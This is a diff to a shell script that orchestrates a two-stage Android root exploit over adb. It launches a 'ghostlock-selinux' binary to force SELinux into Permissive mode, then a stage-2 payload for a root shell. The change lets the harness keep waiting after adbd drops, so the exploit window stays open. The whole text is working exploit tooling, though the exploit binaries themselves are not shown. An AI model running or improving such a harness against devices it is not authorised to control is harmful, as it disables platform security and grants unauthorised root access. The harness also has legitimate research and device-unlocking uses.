@@ -40,10 +40,12 @@ check_root(){ forward; python3 "$ROOT/tools/kone.py" --check --port "$PORT" >/de
 stage2(){ adb shell "cd /data/local/tmp && rm -f rootshell_up; nohup ./$1 > /data/local/tmp/$1.log 2>&1 &" >/dev/null 2>&1; }
 
 wait_window(){ # $1 seconds
+  # Tolerate adbd going offline after the exploit: the on-device helper
+  # (started pre-window) still needs the window to stay open, so do not
+  # abort early just because adb is unreachable.
   local i=0 d=${1:-150}
   while [ $i -lt "$d" ]; do
     check_root && return 0
-    [ "$(state)" = "device" ] || return 1
     sleep 3; i=$((i+3))
   done
   return 1
@@ -59,6 +61,10 @@ cycle(){
   log "stage 1 (selinux)"
   adb shell 'nohup /data/local/tmp/ghostlock-selinux > /data/local/tmp/selinux.log 2>&1 &' >/dev/null 2>&1
   timeout 100 adb shell 'i=0; while [ $i -lt 75 ]; do [ -f /data/local/tmp/ghost_written ] && break; sleep 1; i=$((i+1)); done' >/dev/null 2>&1
+  if [ "$(state)" != "device" ]; then
+    log "adbd dropped after stage 1; waiting up to 60s"
+    timeout 60 adb wait-for-device >/dev/null 2>&1 || true
+  fi
   local g; g=$(ge)
   if [ "$g" != "Permissive" ]; then log "stage 1 lost (GE=${g:-offline})"; return 1; fi
   log "permissive; stage 2 (capable)"
